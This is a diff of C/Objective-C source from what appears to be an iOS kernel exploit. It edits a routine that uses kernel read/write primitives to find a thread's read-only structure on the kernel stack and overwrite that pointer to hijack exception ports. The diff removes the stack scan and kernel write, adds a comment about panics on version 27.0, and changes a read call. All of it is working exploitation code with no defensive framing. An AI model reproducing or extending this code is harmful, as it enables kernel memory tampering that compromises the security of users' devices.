@@ -2021,65 +2021,15 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
             }
         }
 
-        uint64_t pageBase = trunc_page(kernelSP) + 0x3000ULL;
-        if (!is_kaddr_valid(pageBase)) {
-            if (logMiss) printf("[%s:%d] invalid helper stack probe page %#llx\n",
-                   __FUNCTION__, __LINE__, pageBase);
-            continue;
-        }
-        char dataBuff[0x1000];
-        memset(dataBuff, 0, 0x1000);
-        kreadbuf(pageBase, &dataBuff, 0x1000);
-
-        void *match = memmem(dataBuff, 0x1000, &needleVal, sizeof(needleVal));
-        if (!match) {
-            if (logMiss) printf("[%s:%d] Couldn't find g_RC_dummyThreadTro\n", __FUNCTION__, __LINE__);
-            continue;
-        }
-        size_t foundOffset = (size_t)((uint8_t *)match - (uint8_t *)dataBuff);
-        uint64_t found = (uint64_t)foundOffset + 0x3000;
-        memset(dataBuff, 0, 0x1000);
-
-        bool correctTro = false;
-        uint64_t checkAddr = trunc_page(kernelSP) + found + 0x18ULL;
-        uint64_t checkVal  = kread64(checkAddr);
-
-        uint64_t checkAddr2 = trunc_page(kernelSP) + found + 0x10ULL;   // on iPad 7(arm64)/18.3.2, offsets may be different
-        uint64_t checkVal2  = kread64(checkAddr2);
-
-        if (checkVal == exceptionMask || checkVal2 == exceptionMask) {
-            correctTro = true;
-        } else {
-            if (logMiss) printf("[%s:%d] Wrong tro (%#llx/%#llx != %#llx). Retry...\n",
-                   __FUNCTION__, __LINE__, checkVal, checkVal2, exceptionMask);
-            continue;
-        }
-
-        if (found && correctTro) {
-            if (thread_get_task(currThread) == g_RC_taskAddr) {
-                uint64_t tro = thread_get_t_tro(currThread);
-                if (!is_kaddr_valid(tro)) {
-                    printf("[%s:%d] target thread tro invalid %#llx\n",
-                           __FUNCTION__, __LINE__, tro);
-                    continue;
-                }
-                kwrite64(trunc_page(kernelSP) + found, tro);
-                success = true;
-                break;
-            } else {
-                // Round 8: the target thread died mid tro-dance (its slot was
-                // freed/reused — the owning task no longer matches). It will
-                // not come back: stop probing (was 10x 200 ms of pointless
-                // retries and 10 "got empty tro" lines per dead slot, live
-                // copy.log 21:58:32-33), write NOTHING, and let the walk skip
-                // to the next candidate.
-                RC_DEBUG("[%s:%d] target thread gone mid tro-dance — aborting "
-                         "this thread's arming with no write\n",
-                         __FUNCTION__, __LINE__);
-                break;
-            }
-        } else {
-            NSLog(@"[%s:%d] didnt find tro for 0x%llx", __FUNCTION__, __LINE__, (uint64_t)currThread);
+        // Never bulk-read a kernel stack page here: on 27.0 the Terminus
+        // carrier can wedge/panic on that access. Failure to find the exact
+        // saved-x27/spill slot simply retries until the poll budget expires,
+        // then fails closed via the action verification below.
+        if (logMiss) {
+            printf("[%s:%d] tro spill slot not visible yet (kstack=%#llx "
+                   "sp=%#llx)\n", __FUNCTION__, __LINE__,
+                   (unsigned long long)kstack,
+                   (unsigned long long)kernelSP);
         }
     }
 
@@ -2189,7 +2139,7 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
         uint64_t targetTro = thread_get_t_tro(currThread);
         uint64_t expectedPort = task_get_ipc_port_object(task_self(), exceptionPort);
         bool actionOk = false;
-        uint64_t actions = targetTro ? kread64(targetTro + 0x30) : 0;
+        uint64_t actions = targetTro ? kread_ptr(targetTro + 0x30) : 0;
         if (targetTro && expectedPort && is_kaddr_valid(actions)) {
             uint64_t guardPort = kread_ptr(actions + 12ULL * 0x20ULL);
             uint64_t badAccPort = kread_ptr(actions + 1ULL * 0x20ULL);
